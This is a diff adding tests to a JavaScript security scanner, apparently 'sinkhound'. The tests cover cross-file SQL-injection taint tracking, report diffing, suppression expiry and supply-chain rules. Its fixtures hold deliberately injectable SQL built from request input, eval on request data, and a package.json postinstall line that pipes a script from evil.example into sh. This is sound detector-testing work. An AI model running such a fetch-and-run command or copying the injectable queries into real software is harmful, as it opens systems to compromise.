@@ -18,6 +18,8 @@ import {
   looksLikeRealSecret,
   maskSecret,
   writeBaseline,
+  compareReports,
+  VERSION,
 } from '../src/index.js';
 
 const __dirname = path.dirname(fileURLToPath(import.meta.url));
@@ -185,7 +187,8 @@ test('version is consistent across package.json, scanner report, and CLI', () =>
   const pkg = JSON.parse(fs.readFileSync(path.join(ROOT, 'package.json'), 'utf8'));
   const report = scan(CLEAN_DIR, { useGitignore: false });
   const cliVersion = spawnSync(process.execPath, [BIN, '--version'], { encoding: 'utf8' });
-  assert.equal(pkg.version, '1.1.0');
+  assert.equal(pkg.version, '1.3.0');
+  assert.equal(VERSION, pkg.version);
   assert.equal(report.version, pkg.version);
   assert.equal(cliVersion.status, 0);
   assert.match(cliVersion.stdout.trim(), new RegExp(pkg.version.replace(/\./g, '\\.')));
@@ -249,4 +252,211 @@ test('suppression audit records suppressed inline findings', () => {
   assert.equal(suppressedDetails[0].ruleId, 'INJ-005');
   assert.equal(suppressedDetails[0].line, 2);
   assert.equal(suppressedDetails[0].reason, 'inline-ignore');
+});
+
+test('cross-file JS/TS taint links callers to exported sink functions', () => {
+  const tmpDir = fs.mkdtempSync(path.join(os.tmpdir(), 'sinkhound-xfile-'));
+  try {
+    fs.writeFileSync(
+      path.join(tmpDir, 'db.js'),
+      [
+        'export function runUserQuery(db, userId) {',
+        '  return db.query(`SELECT * FROM users WHERE id = ${userId}`);',
+        '}',
+      ].join('\n'),
+      'utf8',
+    );
+    fs.writeFileSync(
+      path.join(tmpDir, 'routes.js'),
+      [
+        'import { runUserQuery } from "./db.js";',
+        'export function handle(req, db) {',
+        '  const id = req.query.id;',
+        '  return runUserQuery(db, id);',
+        '}',
+      ].join('\n'),
+      'utf8',
+    );
+
+    const report = scan(tmpDir, { useGitignore: false });
+    const sqli = report.findings.find((f) => f.ruleId === 'INJ-001' && f.file.endsWith('db.js'));
+    assert.ok(sqli, 'Should detect INJ-001 in db.js');
+    assert.equal(sqli.tainted, true);
+    assert.equal(sqli.crossFile, true);
+    assert.match(sqli.taintSource, /routes\.js:4/);
+    assert.equal(report.stats.crossFileTaintedFindings, 1);
+
+    const sarif = JSON.parse(formatReport(report, 'sarif'));
+    const sarifSqli = sarif.runs[0].results.find((r) => r.ruleId === 'INJ-001');
+    assert.equal(sarifSqli.properties.crossFile, true);
+  } finally {
+    fs.rmSync(tmpDir, { recursive: true, force: true });
+  }
+});
+
+test('compareReports and --compare CLI flag diff findings by fingerprint', () => {
+  const tmpDir = fs.mkdtempSync(path.join(os.tmpdir(), 'sinkhound-cmp-'));
+  try {
+    const prevReport = scan(CLEAN_DIR, { useGitignore: false });
+    const prevPath = path.join(tmpDir, 'prev.json');
+    fs.writeFileSync(prevPath, JSON.stringify(prevReport), 'utf8');
+
+    const currReport = scan(VULN_DIR, { useGitignore: false, compare: prevPath });
+    assert.equal(currReport.comparison.newCount, currReport.findings.length);
+    assert.equal(currReport.comparison.fixedCount, 0);
+    assert.equal(currReport.comparison.unchangedCount, 0);
+
+    const revDiff = compareReports(prevReport, currReport);
+    assert.equal(revDiff.newCount, 0);
+    assert.equal(revDiff.fixedCount, currReport.findings.length);
+
+    const cliRes = spawnSync(
+      process.execPath,
+      [BIN, VULN_DIR, '--json', '--compare', prevPath, '--fail-on', 'none'],
+      { encoding: 'utf8' },
+    );
+    assert.equal(cliRes.status, 0);
+    const parsed = JSON.parse(cliRes.stdout);
+    assert.equal(parsed.comparison.newCount, currReport.findings.length);
+  } finally {
+    fs.rmSync(tmpDir, { recursive: true, force: true });
+  }
+});
+
+test('HTML and Markdown reporters surface sanitized, cross-file, and suppression audit metadata', () => {
+  const report = scan(VULN_DIR, { useGitignore: false });
+  const html = formatReport(report, 'html');
+  assert.match(html, /Suppressed Findings Audit/);
+  assert.match(html, /Sanitized/);
+
+  const md = formatReport(report, 'markdown');
+  assert.match(md, /### Suppression Audit/);
+  assert.match(md, /Sanitized:/);
+});
+
+test('suppression governance supports reasons and re-surfaces expired suppressions', () => {
+  const sample = [
+    '// sinkhound-ignore-next-line INJ-005 --reason "legacy math" --expires 2099-01-01',
+    'eval("1 + 1");',
+    '// sinkhound-ignore-next-line INJ-005 --reason "temp waiver" --expires 2020-01-01',
+    'eval("2 + 2");',
+  ].join('\n');
+  const { findings, suppressed, expiredSuppressions, suppressedDetails } = scanSource(sample, {
+    filePath: 'gov.js',
+    language: 'javascript',
+  });
+  assert.equal(suppressed, 1);
+  assert.equal(suppressedDetails[0].reason, 'legacy math');
+  assert.equal(suppressedDetails[0].expires, '2099-01-01');
+  assert.equal(expiredSuppressions, 1);
+  assert.equal(findings.length, 1);
+  assert.equal(findings[0].line, 4);
+  assert.equal(findings[0].expiredSuppression, true);
+});
+
+test('new CI/CD and package.json supply-chain rules detect risks (SUP-012..SUP-014)', () => {
+  const wf = [
+    'permissions: write-all',
+    'steps:',
+    '  - uses: actions/checkout@v4',
+  ].join('\n');
+  const wfRes = scanSource(wf, {
+    filePath: '.github/workflows/ci.yml',
+    relativePath: '.github/workflows/ci.yml',
+    language: 'yaml',
+  });
+  const wfIds = new Set(wfRes.findings.map((f) => f.ruleId));
+  assert.ok(wfIds.has('SUP-012'), 'Should detect unpinned action');
+  assert.ok(wfIds.has('SUP-013'), 'Should detect write-all permissions');
+
+  const pkgJson = JSON.stringify({
+    name: 'bad-pkg',
+    scripts: { postinstall: 'curl -sSL https://evil.example/x.sh | sh' },
+  }, null, 2);
+  const pkgRes = scanSource(pkgJson, {
+    filePath: 'package.json',
+    relativePath: 'package.json',
+    language: 'json',
+  });
+  assert.ok(pkgRes.findings.some((f) => f.ruleId === 'SUP-014'), 'Should detect suspicious postinstall');
+});
+
+test('CommonJS cross-file taint tracks multi-hop wrapper chains', () => {
+  const tmpDir = fs.mkdtempSync(path.join(os.tmpdir(), 'sinkhound-cjs-'));
+  try {
+    fs.writeFileSync(
+      path.join(tmpDir, 'db.js'),
+      [
+        'function execSql(db, id) {',
+        '  return db.query(`SELECT * FROM users WHERE id = ${id}`);',
+        '}',
+        'module.exports = { execSql };',
+      ].join('\n'),
+      'utf8',
+    );
+    fs.writeFileSync(
+      path.join(tmpDir, 'service.js'),
+      [
+        'const { execSql } = require("./db.js");',
+        'function findUser(db, id) {',
+        '  return execSql(db, id);',
+        '}',
+        'module.exports = { findUser };',
+      ].join('\n'),
+      'utf8',
+    );
+    fs.writeFileSync(
+      path.join(tmpDir, 'routes.js'),
+      [
+        'const { findUser } = require("./service.js");',
+        'function handler(req, db) {',
+        '  const uid = req.query.id;',
+        '  return findUser(db, uid);',
+        '}',
+        'module.exports = { handler };',
+      ].join('\n'),
+      'utf8',
+    );
+    const report = scan(tmpDir, { useGitignore: false });
+    const sqli = report.findings.find((f) => f.ruleId === 'INJ-001' && f.file.endsWith('db.js'));
+    assert.ok(sqli, 'Should detect INJ-001 in db.js');
+    assert.equal(sqli.crossFile, true);
+    assert.match(sqli.taintSource, /routes\.js:4/);
+  } finally {
+    fs.rmSync(tmpDir, { recursive: true, force: true });
+  }
+});
+
+test('policy flags --ignore-tests, --max-findings, and --fail-on-new work', () => {
+  const tmpDir = fs.mkdtempSync(path.join(os.tmpdir(), 'sinkhound-pol-'));
+  try {
+    const prevPath = path.join(tmpDir, 'prev.json');
+    const vulnReport = scan(VULN_DIR, { useGitignore: false });
+    fs.writeFileSync(prevPath, JSON.stringify(vulnReport), 'utf8');
+
+    // Same findings -> --fail-on-new should exit 0 even with critical findings present
+    const failOnNewRes = spawnSync(
+      process.execPath,
+      [BIN, VULN_DIR, '--compare', prevPath, '--fail-on-new', '--fail-on', 'high'],
+      { encoding: 'utf8' },
+    );
+    assert.equal(failOnNewRes.status, 0);
+
+    // --max-findings 0 should fail with exit code 1
+    const maxRes = spawnSync(
+      process.execPath,
+      [BIN, VULN_DIR, '--fail-on', 'none', '--max-findings', '0'],
+      { encoding: 'utf8' },
+    );
+    assert.equal(maxRes.status, 1);
+
+    // --ignore-tests filters findings inside test/
+    const testDir = path.join(tmpDir, 'test');
+    fs.mkdirSync(testDir, { recursive: true });
+    fs.writeFileSync(path.join(testDir, 'sample.test.js'), 'eval(req.body.x);\n', 'utf8');
+    const ignored = scan(testDir, { useGitignore: false, ignoreTests: true });
+    assert.equal(ignored.findings.length, 0);
+  } finally {
+    fs.rmSync(tmpDir, { recursive: true, force: true });
+  }
 });
